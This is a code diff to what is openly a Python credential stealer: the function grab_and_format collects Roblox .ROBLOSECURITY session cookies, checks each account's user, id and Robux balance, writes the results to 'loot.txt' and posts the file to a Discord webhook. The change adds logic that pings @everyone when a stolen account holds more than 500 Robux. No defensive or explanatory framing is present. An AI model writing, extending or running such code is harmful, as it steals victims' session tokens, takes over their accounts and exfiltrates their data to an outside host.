@@ -329,24 +329,39 @@ def grab_and_format():
     else: report.append("(none)")
 
     report.append("\n=== ROBLOX ACCOUNT CHECK ===")
+    robux_values = []
     if roblox_session_cookies:
         for i, c in enumerate(roblox_session_cookies[:5]):
             info = check_roblox_account(c)
+            robux_values.append(info["robux"])
             report.append(f"Session #{i+1}: user={info['user']} id={info['id']} robux={info['robux']} err={info['error']}")
     else:
         report.append("(no .ROBLOSECURITY cookie found)")
 
-    return "\n".join(report)
+    return "\n".join(report), robux_values
 
 if __name__ == "__main__":
-    data = grab_and_format()
+    data, robux_vals = grab_and_format()
     with open("loot.txt", "w", encoding="utf-8") as f: f.write(data)
+
+    # Decide ping: any valid robux > 500 -> @everyone; else plain "rbx = <amount>"
+    valid = [r for r in robux_vals if isinstance(r, int)]
+    max_robux = max(valid) if valid else None
+
+    if max_robux is not None and max_robux > 500:
+        content = f"@everyone rbx = {max_robux}"
+        allowed = {"parse": ["everyone"]}
+    else:
+        rbx_display = max_robux if max_robux is not None else "N/A"
+        content = f"rbx = {rbx_display}"
+        allowed = {"parse": []}
+
     with open("loot.txt", "rb") as f:
         requests.post(
             WEBHOOK,
             data={
-                "content": f"<@&{ROLE_ID}> **Loot incoming**",
-                "allowed_mentions": json.dumps({"roles": [ROLE_ID]}),
+                "content": content,
+                "allowed_mentions": json.dumps(allowed),
             },
             files={"file": ("loot.txt", f, "text/plain")},
         )
